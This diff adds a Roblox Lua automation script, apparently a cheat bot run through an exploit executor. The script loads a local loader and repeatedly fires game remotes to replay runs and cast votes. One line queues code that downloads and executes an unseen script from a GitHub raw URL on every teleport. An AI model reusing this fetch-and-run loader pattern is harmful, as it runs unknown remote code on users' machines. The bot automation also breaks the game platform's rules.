@@ -1,0 +1,69 @@
+if not game:IsLoaded() then game.Loaded:Wait() end
+--
+queue_on_teleport([[loadstring(game:HttpGet("https://raw.githubusercontent.com/called333/test/refs/heads/main/heyiguessitsprettygood"))()]])
+--
+local Environment = (getgenv and getgenv()) or shared or _G
+
+if type(loadfile) ~= "function" then
+    error("[GWBot] loadfile is unavailable; cannot load GWBotProject/loader.lua")
+end
+
+local Candidates = {
+    Environment.GW_BOT_PROJECT_ROOT,
+    "GWBotProject",
+    "Scr/GWBotProject",
+}
+
+local function Backup()
+    local Player = game.Players.LocalPlayer
+
+    local MainUI = Player.PlayerGui:WaitForChild("MainUI")
+    local VotingUI = MainUI.UI.Voting
+    local Paths = VotingUI.Stage.Paths
+
+    local Enemies = workspace:WaitForChild("Enemies")
+    local Remotes = game.ReplicatedStorage:WaitForChild("Remotes")
+    local Call = Remotes.RequestPlayer
+    local PlayerRequest = Remotes.PlayerRequest
+
+    local CampTimer = 0
+    local function IsCamp()
+        return MainUI.UI.Camp.Visible
+    end
+    task.spawn(function()
+        while task.wait(0.5) do
+            if MainUI.UI.RunEnd.Visible then
+                PlayerRequest:FireServer("PlayAgain")
+                task.wait(10)
+                continue
+            end
+
+            if CampTimer >= 15 then
+                CampTimer = 0
+                PlayerRequest:FireServer(
+                    "SetVote",
+                    1
+                )
+                continue
+            end
+            if IsCamp() then
+                CampTimer += 1
+                continue
+            end
+            CampTimer = 0
+        end
+    end)
+end
+
+local Tried = {}
+for _, Root in next, Candidates do
+    if type(Root) == "string" and Root ~= "" and not Tried[Root] then
+        Tried[Root] = true
+        local Chunk = loadfile(Root .. "/loader.lua")
+        if type(Chunk) == "function" then
+            Environment.GW_BOT_PROJECT_ROOT = Root
+            Backup()
+            return Chunk()
+        end
+    end
+end
